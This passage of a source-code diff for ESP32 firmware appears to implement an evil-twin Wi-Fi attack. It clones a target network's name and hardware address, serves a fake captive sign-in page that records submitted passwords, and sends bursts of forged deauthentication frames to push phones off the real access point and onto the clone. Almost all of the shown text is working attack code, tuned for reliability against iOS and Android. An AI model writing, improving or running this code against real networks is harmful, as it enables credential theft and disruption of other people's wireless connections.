+    gPortalPendPass = pass;
+    gPortalPendCred = true;
     portalConnected();
   });
   portal.on("/login", HTTP_GET, []() {
@@ -1351,21 +1675,24 @@ void portalBegin() {
     portal.send(302, "text/plain", "");
   });
   static const char *captive[] = {
-      "/generate_204", "/gen_204", "/mobile/status.php",
-      "/check_network_status.txt", "/connectivity-check.html",
-      "/hotspot-detect.html", "/library/test/success.html", "/success.txt",
-      "/ncsi.txt", "/connecttest.txt", "/redirect", "/canonical.html",
-      "/portal", "/wpad.dat", "/favicon.ico"};
+      "/generate_204", "/gen_204", "/generate204",
+      "/captiveportal/generate_204", "/mobile/status.php",
+      "/check_network_status.txt", "/connectivity-check",
+      "/connectivity-check.html", "/hotspot-detect.html",
+      "/library/test/success.html", "/success.txt", "/ncsi.txt",
+      "/connecttest.txt", "/redirect", "/canonical.html", "/portal",
+      "/wpad.dat", "/favicon.ico"};
   for (size_t i = 0; i < sizeof(captive) / sizeof(captive[0]); i++) {
     portal.on(captive[i], HTTP_ANY, []() {
       noteVisitor();
-      // Before a recording every probe gets the page so the sign-in sheet
-      // shows up. Afterwards the probes must look like a working connection or
-      // the phone keeps flagging the network as unauthenticated.
+      String uri = portal.uri();
+      // Before a capture every probe gets the page so the sign-in sheet shows
+      // up. Afterwards the probes must look like a working connection or the
+      // phone keeps flagging the network as unauthenticated.
       if (visitorDone(visitorKey())) {
-        String uri = portal.uri();
         portalNoCache();
-        if (uri == "/generate_204" || uri == "/gen_204") {
+        if (uri == "/generate_204" || uri == "/gen_204" ||
+            uri == "/captiveportal/generate_204") {
           portal.send(204, "text/plain", "");
           return;
         }
@@ -1382,6 +1709,11 @@ void portalBegin() {
           return;
         }
         portal.send(204, "text/plain", "");
+        return;
+      }
+      if (uri == "/wpad.dat" || uri == "/favicon.ico") {
+        portalNoCache();
+        portal.send(404, "text/plain", "");
         return;
       }
       portalPage(false, "");
@@ -1456,6 +1788,46 @@ void portalSeenAdd(const uint8_t *mac) {
   memcpy(gPortalSeenMac[11], mac, 6);
 }
 
+bool portalGuardWas(const uint8_t *mac) {
+  for (int i = 0; i < gPortalGuardCount; i++)
+    if (memcmp(gPortalGuardMac[i], mac, 6) == 0) return true;
+  return false;
+}
+
+// Poll the clone's real station list. Every MAC that ever joined is remembered;
+// a leave clears the short join hold and arms the next kick immediately.
+int portalPollSta(uint32_t now, wifi_sta_list_t &st) {
+  memset(&st, 0, sizeof(st));
+  if (esp_wifi_ap_get_sta_list(&st) != ESP_OK) st.num = 0;
+  int sta = st.num;
+  if (sta < 0) sta = 0;
+  if (sta > ESP_WIFI_MAX_CONN_NUM) sta = ESP_WIFI_MAX_CONN_NUM;
+  bool changed = ((uint8_t)sta != gPortalStaCount);
+  if (!changed) {
+    for (int i = 0; i < sta; i++) {
+      if (memcmp(gPortalStaMac[i], st.sta[i].mac, 6) != 0) {
+        changed = true;
+        break;
+      }
+    }
+  }
+  if (changed) {
+    bool wasJoined = gPortalStaCount > 0;
+    gPortalStaCount = (uint8_t)sta;
+    for (int i = 0; i < sta; i++) {
+      memcpy(gPortalStaMac[i], st.sta[i].mac, 6);
+      portalSeenAdd(st.sta[i].mac);
+    }
+    if (wasJoined != (sta > 0)) {
+      gPortalJoinUntil = 0;
+      gPortalGuardCount = 0;
+      memset(gPortalGuardMac, 0, sizeof(gPortalGuardMac));
+      if (sta == 0) gLastKick = now - kPortalKickMs;
+    }
+  }
+  return sta;
+}
+
 static void utf8Pop(String &s) {
   int n = s.length();
   if (n <= 0) return;
@@ -1464,7 +1836,77 @@ static void utf8Pop(String &s) {
   s.remove(k);
 }
 
-bool portalStart(int idx, int twin) {
+void clearPortalSession() {
+  gPortalSsid = "";
+  gPortalWpa2 = false;
+  gPortalCh = 0;
+  gPortalStaCount = 0;
+  memset(gPortalStaMac, 0, sizeof(gPortalStaMac));
+  gPortalSeenCount = 0;
+  memset(gPortalSeenMac, 0, sizeof(gPortalSeenMac));
+  gPortalGuardCount = 0;
+  memset(gPortalGuardMac, 0, sizeof(gPortalGuardMac));
+  gPortalJoinUntil = 0;
+  gPortalLastPoll = 0;
+  gPortalKickCursor = 0;
+  gPortalKick = false;
+  gLastKick = 0;
+  gPortalStaEvent = false;
+  gVisitorCount = 0;
+  memset(gVisitors, 0, sizeof(gVisitors));
+  memset(gPortalBssid, 0, sizeof(gPortalBssid));
+  memset(gPortalOwnMac, 0, sizeof(gPortalOwnMac));
+  gPortalPendCred = false;
+  gPortalPendSsid = "";
+  gPortalPendPass = "";
+}
+
+bool restoreControlAp() {
+  WiFi.softAPdisconnect(true);
+  delay(40);
+  WiFi.mode(WIFI_AP);
+  if (gDefaultMacValid) {
+    uint8_t cur[6] = {0};
+    esp_wifi_get_mac(WIFI_IF_AP, cur);
+    if (memcmp(cur, gDefaultApMac, 6) != 0) {
+      esp_wifi_stop();
+      delay(40);
+      esp_wifi_set_mac(WIFI_IF_AP, gDefaultApMac);
+      esp_wifi_start();
+      delay(40);
+    }
+  }
+  String pass = readWebPass();
+  bool ok = WiFi.softAP("CYDRA-CONTROL", pass.c_str(), gControlCh, 0, 8);
+  if (!ok) {
+    delay(120);
+    WiFi.softAPdisconnect(true);
+    delay(40);
+    WiFi.mode(WIFI_AP);
+    ok = WiFi.softAP("CYDRA-CONTROL", pass.c_str(), gControlCh, 0, 8);
+  }
+  restorePortalDns();
+  restorePortalRadioPrefs();
+  gPortalOn = false;
+  clearPortalSession();
+  gMode = M_IDLE;
+  gHop = gControlCh;
+  gHopAt = millis();
+  gHopAway = false;
+  gWasBusy = false;
+  gHomeCh = 0;
+  gPeekCh = 0;
+  gControlApDown = !ok;
+  return ok;
+}
+
+bool rollbackControlAp(const char *why) {
+  bool ok = restoreControlAp();
+  gMsg = String(why) + (ok ? "" : "; control AP restore failed");
+  return false;
+}
+
+bool portalStart(int idx, int twin, const String &manualKey) {
   if (idx < 0 || idx >= gScanCount) {
     gMsg = "scan first, then pick a network";
     return false;
@@ -1474,27 +1916,41 @@ bool portalStart(int idx, int twin) {
     gMsg = "hidden SSID can't be cloned";
     return false;
   }
-  if (gPortalOn) portalStop();
-  if (twin < 0 || twin > 3) twin = 0;
+  if (gPortalOn) portalStop();               // already serving a twin
+  if (twin < 0 || twin > 4) twin = 0;
 
-  // A clone of a saved WPA2 network must speak WPA2 with the known key, or
-  // iOS tries its saved profile against an open AP, fails, and falls back to
-  // the real AP. Without a valid key keep the open clone on a distinct SSID
-  // (except the explicit exact-BSSID style, which warns in gMsg).
+  // Default style 0 is a full open clone: exact SSID + exact BSSID so the
+  // phone merges it with the real AP. Style 4 auto-selects a WPA2 exact clone
+  // (RSN) using the typed passphrase when given, else the key already saved
+  // for this SSID; without a valid key it falls back to the open full clone.
   String known = knownKeyFor(baseSsid);
   bool openNet = gScan[idx].open;
-  bool useWpa2 = !openNet && validWpa2Key(known);
+  bool useWpa2 = false;
+  bool wpa2Fallback = false;
+  if (twin == 4) {
+    if (openNet) {
+      twin = 0;
+      wpa2Fallback = true;
+    } else if (manualKey.length()) {
+      if (!validWpa2Key(manualKey)) {
+        gMsg = "WPA2 key must be 8-63 printable characters";
+        return false;
+      }
+      known = manualKey;
+      useWpa2 = true;
+    } else if (validWpa2Key(known)) {
+      useWpa2 = true;
+    } else {
+      twin = 0;
+      wpa2Fallback = true;
+    }
+  }
   String ssid = baseSsid;
   bool openExactWarn = false;
   if (useWpa2) {
     while (ssid.length() > 32) utf8Pop(ssid);
-  } else if (twin == 0) {
-    if (openNet) {
-      while (ssid.length() > 32) utf8Pop(ssid);  // open AP: exact name clone
-    } else {
-      while (ssid.length() > 31) utf8Pop(ssid);
-      ssid += " ";
-    }
+  } else if (twin == 0 || twin == 4) {
+    while (ssid.length() > 32) utf8Pop(ssid);  // exact-name open clone
   } else if (twin == 1) {
     while (ssid.length() > 29) utf8Pop(ssid);
     ssid += "\u200B";
@@ -1513,7 +1969,9 @@ bool portalStart(int idx, int twin) {
   WiFi.mode(WIFI_AP);
   delay(40);
 
-  bool cloneBssid = (twin == 3);
+  // Full clone (style 0) and WPA2 clone (style 4) copy the target BSSID.
+  // Suffix styles (1, 2) and own-BSSID style 3 keep the control AP MAC.
+  bool cloneBssid = (twin == 0 || twin == 4);
   uint8_t targetMac[6];
   memcpy(targetMac, gScan[idx].bssid, 6);
   bool bssidFail = false;
@@ -1523,51 +1981,42 @@ bool portalStart(int idx, int twin) {
     if (memcmp(cur, targetMac, 6) != 0) {
       esp_wifi_stop();
       delay(80);
-      esp_wifi_set_mac(WIFI_IF_AP, targetMac);
+      bool setOk = esp_wifi_set_mac(WIFI_IF_AP, targetMac) == ESP_OK;
       esp_wifi_start();
       delay(80);
+      memset(cur, 0, sizeof(cur));
       esp_wifi_get_mac(WIFI_IF_AP, cur);
+      bssidFail = !setOk || memcmp(cur, targetMac, 6) != 0;
     }
-    bssidFail = memcmp(cur, targetMac, 6) != 0;
+    if (bssidFail) return rollbackControlAp("clone BSSID refused");
   }
+  // Channels 12/13 need a 1-13 country; default "01" only allows 1-11.
+  bool ch13 = gScan[idx].ch > 11;
+  bool ccOk = !ch13 || portalSetCountry13();
   const char *apPass = useWpa2 ? known.c_str() : nullptr;
   if (!WiFi.softAP(ssid.c_str(), apPass, gScan[idx].ch, 0, 8)) {
-    // Failed clone must hand the radio back to the control AP (including its
-    // original MAC) so the dashboard stays reachable.
-    WiFi.softAPdisconnect(true);
-    delay(40);
-    WiFi.mode(WIFI_AP);
-    if (gDefaultMacValid) {
-      uint8_t cur[6] = {0};
-      esp_wifi_get_mac(WIFI_IF_AP, cur);
-      if (memcmp(cur, gDefaultApMac, 6) != 0) {
-        esp_wifi_stop();
-        delay(40);
-        esp_wifi_set_mac(WIFI_IF_AP, gDefaultApMac);
-        esp_wifi_start();
-        delay(40);
-      }
+    return rollbackControlAp((ch13 && !ccOk) ? "channel 12/13 unavailable"
+                                             : "portal start failed");
+  }
+  if (cloneBssid) {
+    uint8_t cur[6] = {0};
+    if (esp_wifi_get_mac(WIFI_IF_AP, cur) != ESP_OK ||
+        memcmp(cur, targetMac, 6) != 0) {
+      return rollbackControlAp("clone BSSID mismatch");
     }
-    WiFi.softAP("CYDRA-CONTROL", readWebPass().c_str(), gControlCh, 0, 8);
-    restorePortalDns();
-    syncHop();
-    gMode = M_IDLE;
-    gMsg = "portal start failed";
-    return false;
   }
 
-  // softAP() can land on a different channel than requested; the clone must
-  // sit on the target channel so beacons and kicks share one channel.
   uint8_t prim = 0;
   wifi_second_chan_t sec = WIFI_SECOND_CHAN_NONE;
   esp_wifi_get_channel(&prim, &sec);
   if (prim != gScan[idx].ch) {
     esp_wifi_set_channel(gScan[idx].ch, WIFI_SECOND_CHAN_NONE);
-    delay(20);
     prim = 0;
     esp_wifi_get_channel(&prim, &sec);
   }
-  syncHop();
+  bool chMismatch = (prim != gScan[idx].ch);
+  gHop = gScan[idx].ch;
+  gHopAt = millis();
   gPortalCh = gScan[idx].ch;
   memcpy(gPortalBssid, gScan[idx].bssid, 6);
   memset(gPortalOwnMac, 0, sizeof(gPortalOwnMac));
@@ -1590,6 +2039,23 @@ bool portalStart(int idx, int twin) {
     }
     if (cfgDirty) esp_wifi_set_config(WIFI_IF_AP, &apCfg);
   }
+  // Keep the clone client alive while it types in the portal: default 300 s
+  // and 25 s both dropped idle phones mid-entry. A phone leaving sends a
+  // disassoc, so a long timeout is safe.
+#if defined(ESP_IDF_VERSION) && ESP_IDF_VERSION >= ESP_IDF_VERSION_VAL(4, 4, 0)
+  if (!gPortalInactiveSaved) {
+    uint16_t prevInactive = 300;
+    if (esp_wifi_get_inactive_time(WIFI_IF_AP, &prevInactive) != ESP_OK)
+      prevInactive = 300;
+    gPortalOldInactive = prevInactive;
+    gPortalInactiveSaved = true;
+  }
+  esp_err_t inactErr = esp_wifi_set_inactive_time(WIFI_IF_AP, 3600);
+  if (inactErr == ESP_OK)
+    Serial.println("[PORTAL] sta inactive timeout 3600s");
+  else
+    Serial.printf("[PORTAL] sta inactive err=%d\n", (int)inactErr);
+#endif
   if (!gTxPowerSaved && esp_wifi_get_max_tx_power(&gPrevTxPower) == ESP_OK)
     gTxPowerSaved = true;
   if (!gRadioPrefsSaved) {
@@ -1601,110 +2067,161 @@ bool portalStart(int idx, int twin) {
   WiFi.setAutoReconnect(false);
   WiFi.setSleep(false);
 
-  // Wait briefly for the softAP netif IP (never done in the hot loop).
+  // Wait for the softAP netif IP (never done in the hot loop). A zero IP
+  // would bind DNS and DHCP opt 6 to 0.0.0.0, so fail the start instead.
   uint32_t ipWait = millis();
-  while (WiFi.softAPIP() == IPAddress(0, 0, 0, 0) && millis() - ipWait < 150)
-    delay(1);
+  while (WiFi.softAPIP() == IPAddress(0, 0, 0, 0) && millis() - ipWait < 1200) {
+    delay(5);
+    yield();
+  }
+  if (WiFi.softAPIP() == IPAddress(0, 0, 0, 0)) {
+    return rollbackControlAp("portal start failed");
+  }
 
-  // DHCP option 6 first, then DNS/HTTP: the very first lease after joining
-  // must point every lookup at the portal so the captive sheet pops at once.
+  gPortalSsid = ssid;
+  gPortalHits = 0;
+  gPortalKicks = 0;
+  gLastKick = 0;
+  gPortalLastPoll = 0;
+  gPortalJoinUntil = 0;
+  gPortalStaCount = 0;
+  memset(gPortalStaMac, 0, sizeof(gPortalStaMac));
+  gPortalSeenCount = 0;
+  memset(gPortalSeenMac, 0, sizeof(gPortalSeenMac));
+  gPortalGuardCount = 0;
+  memset(gPortalGuardMac, 0, sizeof(gPortalGuardMac));
+  gPortalKickCursor = 0;
+  gPortalStaEvent = false;
+  gBeaconReq = 0;  // a pending beacon stop must not tear down a new portal
+  gVisitorCount = 0;
+  gPortalKick = true;
+  gMode = M_PORTAL;
+  gPortalOn = true;
+  gPortalWpa2 = useWpa2;
+  dns.setTTL(60);  // keep iOS from expiring the resolved address mid-fetch
+  dns.setErrorReplyCode(DNSReplyCode::NoError);
+  gDnsOk = dns.start(53, "*", WiFi.softAPIP());
+  gDnsRetryAt = millis();
+  portalBegin();  // registers handlers and opens HTTP before DHCP opt 6
+
+  // DHCP option 6 last, back-to-back with DNS/HTTP: the first lease after
+  // joining points at a bound resolver and a listening socket.
   esp_netif_t *apNetif = esp_netif_get_handle_from_ifkey("WIFI_AP_DEF");
   if (apNetif) {
     esp_netif_ip_info_t ipInfo;
     if (esp_netif_get_ip_info(apNetif, &ipInfo) == ESP_OK) {
       esp_err_t e = esp_netif_dhcps_stop(apNetif);
       if (e == ESP_OK || e == ESP_ERR_ESP_NETIF_DHCP_ALREADY_STOPPED) {
-        esp_ip4_addr_t cur = {};
+        if (esp_netif_get_dns_info(apNetif, ESP_NETIF_DNS_MAIN,
+                                   &gPortalOldDns) != ESP_OK)
+          memset(&gPortalOldDns, 0, sizeof(gPortalOldDns));
+        uint8_t cur = 1;
         if (esp_netif_dhcps_option(apNetif, ESP_NETIF_OP_GET,
                                    ESP_NETIF_DOMAIN_NAME_SERVER, &cur,
                                    sizeof(cur)) == ESP_OK)
-          gPortalOldDns = cur;
-        else
-          memset(&gPortalOldDns, 0, sizeof(gPortalOldDns));
-        if (esp_netif_dhcps_option(apNetif, ESP_NETIF_OP_SET,
-                                   ESP_NETIF_DOMAIN_NAME_SERVER, &ipInfo.ip,
-                                   sizeof(ipInfo.ip)) == ESP_OK)
-          gPortalDnsSaved = true;
-        esp_netif_dhcps_start(apNetif);
+          gPortalOldDnsEnable = cur;
+        esp_netif_dns_info_t dnsInfo = {};
+        dnsInfo.ip.type = ESP_IPADDR_TYPE_V4;
+        dnsInfo.ip.u_addr.ip4 = ipInfo.ip;
+        esp_err_t d = esp_netif_set_dns_info(apNetif, ESP_NETIF_DNS_MAIN, &dnsInfo);
+        uint8_t en = 1;
+        esp_err_t o = esp_netif_dhcps_option(apNetif, ESP_NETIF_OP_SET,
+                                             ESP_NETIF_DOMAIN_NAME_SERVER, &en,
+                                             sizeof(en));
+        if (d != ESP_OK || o != ESP_OK)
+          Serial.printf("[PORTAL] dns apply err=%d/%d\n", (int)d, (int)o);
+        gPortalDnsSaved = true;
+        esp_err_t s = esp_netif_dhcps_start(apNetif);
+        if (s != ESP_OK && s != ESP_ERR_ESP_NETIF_DHCP_ALREADY_STARTED)
+          Serial.printf("[PORTAL] dhcps start err=%d\n", (int)s);
       }
     }
   }
 
-  gPortalSsid = ssid;
-  gPortalHits = 0;
-  gPortalLastHits = 0;
-  gPortalPauseUntil = millis() + 2500;  // calm runway for iOS auth + DHCP
-  gPortalPrevSta = 0;
-  gPortalStaCount = 0;
-  gPortalSeenCount = 0;
-  gPortalFreshCount = 0;
-  gPortalKickCursor = 0;
-  gPortalStaEvent = false;
-  gVisitorCount = 0;
-  gPortalDisassoc = true;
-  gMode = M_PORTAL;
-  gPortalOn = true;
-  dns.setTTL(2);
-  dns.setErrorReplyCode(DNSReplyCode::NoError);
-  gDnsOk = dns.start(53, "*", WiFi.softAPIP());
-  gDnsRetryAt = millis();
-  portalBegin();
   wifi_tests::sniffSetCloneMac(gPortalOwnMac);
   wifi_tests::sniffAssocPending();
   wifi_tests::wifiSetProbeLearning(false);
   wifi_tests::sniffStart(gScan[idx].bssid, gScan[idx].ch);
 
   String tag;
-  if (useWpa2) tag = " (wpa2 exact)";
-  else if (openNet) tag = (twin == 0 || twin == 3) ? " (open exact)" : " (open)";
+  if (useWpa2) tag = manualKey.length() ? " (WPA2 exact, typed key)" : " (WPA2 exact, saved key)";
+  else if (wpa2Fallback && !openNet) tag = " (open, no saved key)";
+  else if (openNet) tag = (twin == 0) ? " (open full clone)" : (twin == 3) ? " (open own bssid)" : " (open)";
   else if (openExactWarn) tag = " (open, no saved key)";
-  else tag = " (open twin)";
-  if (bssidFail) tag += " mac refused";
+  else tag = (twin == 0) ? " (open full clone)" : " (open twin)";
+  if (chMismatch) tag += " ch mismatch";
+  gControlApDown = false;
   gMsg = String("portal up on '") + ssid + "'" + tag;
   return true;
 }
 
 void portalStop() {
   if (!gPortalOn) return;
+  portalFlushPendingCred();
   gPortalOn = false;
   portal.stop();
   dns.stop();
   gDnsOk = false;
   wifi_tests::sniffStop();
   wifi_tests::wifiSetProbeLearning(true);
-  gPortalSsid = "";
-  gPortalCh = 0;
-  gPortalStaCount = 0;
-  gPortalSeenCount = 0;
-  gPortalFreshCount = 0;
-  gPortalStaEvent = false;
-  memset(gPortalBssid, 0, sizeof(gPortalBssid));
-  memset(gPortalOwnMac, 0, sizeof(gPortalOwnMac));
-  WiFi.softAPdisconnect(true);
-  delay(60);
-  WiFi.mode(WIFI_AP);
-  if (gDefaultMacValid) {
-    uint8_t cur[6] = {0};
-    esp_wifi_get_mac(WIFI_IF_AP, cur);
-    if (memcmp(cur, gDefaultApMac, 6) != 0) {
-      esp_wifi_stop();
-      delay(60);
-      esp_wifi_set_mac(WIFI_IF_AP, gDefaultApMac);
-      esp_wifi_start();
-      delay(60);
+  clearPortalSession();
+  wifi_tests::railClear();
+  bool ok = restoreControlAp();
+  gMode = M_IDLE;
+  gMsg = ok ? "portal stopped" : "portal stop: control AP restore failed";
+}
+
+// True only while a real join-progress window is open; keeps the epoch check
+// from latching after ~24.8 days of uptime when millis() passes 2^31.
+static inline bool portalJoinHeld(uint32_t now) {
+  return gPortalJoinUntil != 0 &&
+         (int32_t)(now - gPortalJoinUntil) < 0;
+}
+
+// Broadcast deauth from the clone BSSID one frame at a time so the softAP
+// station list is re-checked between frames and the burst aborts the moment
+// a phone joins. Mirrors wifi_tests::sendDeauth's 12-frame burst.
+static int portalBroadcastDeauth(wifi_sta_list_t &st) {
+  static const uint8_t reasons[3] = {0x07, 0x01, 0x02};
+  static uint8_t reasonIdx = 0;
+  static uint16_t seq = 0;
+  uint8_t reason = reasons[reasonIdx++ % 3];
+  int frames = 0;
+  for (int repeat = 0; repeat < 3; repeat++) {
+    for (int dir = 0; dir < 4; dir++) {
+      if (portalPollSta(millis(), st) > 0 || gPortalStaEvent) return frames;
+      uint8_t f[26] = {0};
+      f[0] = (dir & 1) ? 0xA0 : 0xC0;  // deauth / disassoc
+      bool toSta = (dir < 2);
+      if (toSta) {
+        memset(f + 4, 0xFF, 6);
+        memcpy(f + 10, gPortalBssid, 6);
+        memcpy(f + 16, gPortalBssid, 6);
+      } else {
+        memcpy(f + 4, gPortalBssid, 6);
+        memset(f + 10, 0xFF, 6);
+        memcpy(f + 16, gPortalBssid, 6);
+      }
+      uint16_t sc = (uint16_t)((seq++ & 0x0FFF) << 4);
+      f[22] = (uint8_t)(sc & 0xFF);
+      f[23] = (uint8_t)(sc >> 8);
+      f[24] = reason;
+      esp_err_t err = esp_wifi_80211_tx(WIFI_IF_AP, f, sizeof(f), true);
+      for (uint8_t i = 0; err == ESP_ERR_NO_MEM && i < 20; i++) {
+        delayMicroseconds(180);
+        if ((i & 3) == 3) yield();
+        err = esp_wifi_80211_tx(WIFI_IF_AP, f, sizeof(f), true);
+      }
+      if (err == ESP_OK) frames++;
+      // Keep DNS/HTTP moving between frames of a burst.
+      dns.processNextRequest();
+      if (dir & 1) {
+        portal.handleClient();
+        portalFlushPendingCred();
+      }
     }
   }
-  String pass = readWebPass();
-  WiFi.softAP("CYDRA-CONTROL", pass.c_str(), gControlCh, 0, 8);
-  restorePortalDns();
-  restorePortalRadioPrefs();
-  gMode = M_IDLE;
-  gMsg = "portal stopped";
-  gHopAway = false;
-  gWasBusy = false;
-  gHomeCh = 0;
-  gPeekCh = 0;
-  syncHop();
+  return frames;
 }
 
 // --------------------------------------------------------------------------
@@ -1717,6 +2234,12 @@ void tick() {
   // nothing can hop, scan or overwrite the channel while the clone is up.
   if (gPortalOn) {
     uint32_t now = millis();
+    uint32_t tickStart = now;
+
+    // 0) Service the captive resolver and page even inside a long tick.
+    dns.processNextRequest();
+    portal.handleClient();
+    portalFlushPendingCred();
 
     // 1) Pin the clone to its target channel; restore immediately on drift.
     uint8_t ch = 0;
@@ -1727,107 +2250,116 @@ void tick() {
     // 2) DNS must stay live: retry the bind if it failed at start.
     if (!gDnsOk && now - gDnsRetryAt >= 500) {
       gDnsRetryAt = now;
+      dns.setTTL(60);
       gDnsOk = dns.start(53, "*", WiFi.softAPIP());
     }
 
-    // 3) Poll associated stations every tick. Remember every MAC that ever
-    //    joined our clone and raise a long quiet window on any change.
+    // 3) Poll the clone's station list every 25 ms. Joined stations are
+    //    sacred: never unicast them, never broadcast while any is associated.
     wifi_sta_list_t st;
-    memset(&st, 0, sizeof(st));
-    if (esp_wifi_ap_get_sta_list(&st) != ESP_OK) st.num = 0;
-    int sta = st.num;
-    if (sta < 0) sta = 0;
-    if (sta > ESP_WIFI_MAX_CONN_NUM) sta = ESP_WIFI_MAX_CONN_NUM;
-    bool staChanged = ((uint8_t)sta != gPortalStaCount);
-    if (!staChanged) {
-      for (int i = 0; i < sta; i++) {
-        if (memcmp(gPortalStaMac[i], st.sta[i].mac, 6) != 0) {
-          staChanged = true;
-          break;
-        }
-      }
-    }
-    if (staChanged) {
-      gPortalStaCount = (uint8_t)sta;
-      for (int i = 0; i < sta; i++) {
-        memcpy(gPortalStaMac[i], st.sta[i].mac, 6);
-        portalSeenAdd(st.sta[i].mac);
-      }
-      gPortalPauseUntil = now + 6000;  // post-join / post-leave quiet window
-    }
-    bool exactClone = memcmp(gPortalOwnMac, gPortalBssid, 6) == 0;
-    if (gPortalStaEvent) {  // AP_STACONNECTED: works with exact-BSSID clone
-      gPortalStaEvent = false;
-      gPortalPauseUntil = now + 6000;
-    }
-    // In an exact-BSSID clone the sniffer cannot tell our joiner from a client
-    // authenticating to the real AP: don't let real-AP churn renew a global
-    // 4 s pause; the fresh-candidate hold below protects a joiner instead.
-    bool assocPending = wifi_tests::sniffAssocPending();
-    if (assocPending && !exactClone) gPortalPauseUntil = now + 4000;
-    if (gPortalHits != gPortalLastHits) {
-      gPortalLastHits = gPortalHits;
-      gPortalPauseUntil = now + 6000;
-    }
-    if (sta > 0 && gPortalPrevSta == 0) gPortalPauseUntil = now + 4000;
-    gPortalPrevSta = (uint8_t)sta;
+    st.num = 0;
+    if (now - gPortalLastPoll >= kPortalStaPollMs) {
+      gPortalLastPoll = now;
+      portalPollSta(now, st);
 
-    // 4) Unicast kicks to clients still on the real AP, even when a guest
-    //    sits on the clone. Keep quiet windows, never kick our own
-    //    STA/guard/ever-seen MAC; budgeted so DNS/HTTP stay serviced.
-    if (gPortalDisassoc &&
-        (int32_t)(now - gPortalPauseUntil) >= 0 &&
-        now - gLastDisassoc >= 450) {
-      gLastDisassoc = now;
-      wifi_tests::ClientRef clients[24];
-      int n = wifi_tests::sniffCopy(clients, 24);
-      int kicked = 0;
-      for (int k = 0; k < n && kicked < 4; k++) {
-        int i = (gPortalKickCursor + k) % n;
-        const wifi_tests::ClientRef &orig = clients[i];
-        if (orig.mac[0] & 0x01) continue;  // never broadcast/multicast
-        if (orig.ap[0] & 0x01) continue;
-        if (memcmp(orig.ap, gPortalBssid, 6) != 0) continue;
-        if (memcmp(orig.mac, gPortalOwnMac, 6) == 0) continue;
-        if (memcmp(orig.mac, gPortalBssid, 6) == 0) continue;
-        if (staListHas(st, orig.mac)) continue;  // own STA list always wins
-        if (wifi_tests::sniffGuardProtected(orig.mac)) continue;  // mid-assoc guard
-        if (portalSeenHas(orig.mac)) continue;   // ever joined our clone
-        if (exactClone) {
-          int fi = -1;
-          for (int j = 0; j < gPortalFreshCount; j++)
-            if (memcmp(gPortalFreshMac[j], orig.mac, 6) == 0) { fi = j; break; }
-          if (fi < 0) {
-            if (gPortalFreshCount < 16) fi = gPortalFreshCount++;
-            else {
-              fi = 0;
-              for (int j = 1; j < 16; j++)
-                if ((int32_t)(gPortalFreshAt[j] - gPortalFreshAt[fi]) < 0) fi = j;
-            }
-            memcpy(gPortalFreshMac[fi], orig.mac, 6);
-            gPortalFreshAt[fi] = now;
-            continue;
-          }
-          if (now - gPortalFreshAt[fi] < 1500) continue;
+      // Short join-progress window renewed only by real handshake frames:
+      // assoc/auth/EAPOL latched by the sniffer, AP_STACONNECTED, or a MAC
+      // newly showing the sniffer's guard. Stale guards never extend it.
+      bool progress = wifi_tests::sniffAssocPending();
+      if (gPortalStaEvent) {
+        gPortalStaEvent = false;
+        progress = true;
+      }
+      wifi_tests::ClientRef cl[24];
+      int cn = wifi_tests::sniffCopy(cl, 24);
+      uint8_t guards[16][6];
+      int gn = 0;
+      for (int i = 0; i < cn && gn < 16; i++) {
+        const uint8_t *mac = cl[i].mac;
+        if (mac[0] & 0x01) continue;
+        if (memcmp(cl[i].ap, gPortalBssid, 6) != 0) continue;
+        if (memcmp(mac, gPortalOwnMac, 6) == 0 ||
+            memcmp(mac, gPortalBssid, 6) == 0) continue;
+        if (!wifi_tests::sniffGuardProtected(mac)) continue;
+        if (!portalGuardWas(mac)) progress = true;
+        memcpy(guards[gn++], mac, 6);
+      }
+      gPortalGuardCount = (uint8_t)gn;
+      if (gn) memcpy(gPortalGuardMac, guards, (size_t)gn * 6);
+      else memset(gPortalGuardMac, 0, sizeof(gPortalGuardMac));
+      if (progress) gPortalJoinUntil = now + kPortalJoinHoldMs;
+    }
+
+    // 4) Kick every 120-180 ms while the clone is empty; while it has
+    //    clients only unicast non-joined real-AP clients at 200-300 ms.
+    //    Tiny bursts keep DNS/HTTP responsive.
+    if (gPortalKick) {
+      uint32_t interval = gPortalStaCount ? kPortalJoinedKickMs : kPortalKickMs;
+      if (now - gLastKick >= interval) {
+        // Re-poll right before sending so a station that joined since the
+        // last poll is never kicked and never sees a broadcast.
+        int sta = portalPollSta(now, st);
+        gLastKick = now;
+        wifi_tests::ClientRef clients[24];
+        int n = wifi_tests::sniffCopy(clients, 24);
+        int kicked = 0;
+        for (int k = 0; k < n && kicked < kPortalUnicastBudget; k++) {
+          int i = (gPortalKickCursor + k) % n;
+          const wifi_tests::ClientRef &orig = clients[i];
+          if (orig.mac[0] & 0x01) continue;  // never broadcast/multicast
+          if (orig.ap[0] & 0x01) continue;
+          if (memcmp(orig.ap, gPortalBssid, 6) != 0) continue;
+          if (memcmp(orig.mac, gPortalOwnMac, 6) == 0) continue;
+          if (memcmp(orig.mac, gPortalBssid, 6) == 0) continue;
+          // Re-poll before every unicast: a station that joined our clone
+          // since the last poll must be skipped, never kicked.
+          sta = portalPollSta(millis(), st);
+          if (staListHas(st, orig.mac)) continue;  // own STA list always wins
+          if (wifi_tests::sniffGuardProtected(orig.mac)) continue;
+          wifi_tests::ClientRef c = orig;
+          c.ch = 0;  // no retune from the kick path
+          wifi_tests::sendDeauth(c);
+          gSent++;
+          gPortalKicks++;
+          kicked++;
+          gPortalKickCursor = (uint8_t)((i + 1) % n);
+          dns.processNextRequest();
+          portal.handleClient();
+          portalFlushPendingCred();
         }
-        wifi_tests::ClientRef c = orig;
-        c.ch = 0;  // no retune from the kick path
-        wifi_tests::sendDeauth(c);
-        gSent++;
-        kicked++;
-        gPortalKickCursor = (uint8_t)((i + 1) % n);
+        // Broadcast from the target BSSID every tick while no clone client
+        // exists and no short join hold is active, regardless of unicasts.
+        uint32_t bnow = millis();
+        bool joinHeld = portalJoinHeld(bnow);
+        if (sta == 0 && !joinHeld && !gPortalStaEvent) {
+          // Last check right before broadcast: a joiner may have landed
+          // while the unicast bursts above were on air.
+          sta = portalPollSta(bnow, st);
+          bnow = millis();
+          joinHeld = portalJoinHeld(bnow);
+          if (sta == 0 && !joinHeld && !gPortalStaEvent) {
+            int bf = portalBroadcastDeauth(st);
+            if (bf > 0) {
+              gSent++;
+              gPortalKicks++;
+            }
+          }
+        }
       }
-      // Broadcast fallback from the real AP BSSID when no unicast client is
-      // known yet. Never in an exact-BSSID clone (our guest shares that BSSID)
-      // and never while a guest sits on the clone.
-      if (kicked == 0 && sta == 0 && !exactClone) {
-        wifi_tests::ClientRef bc;
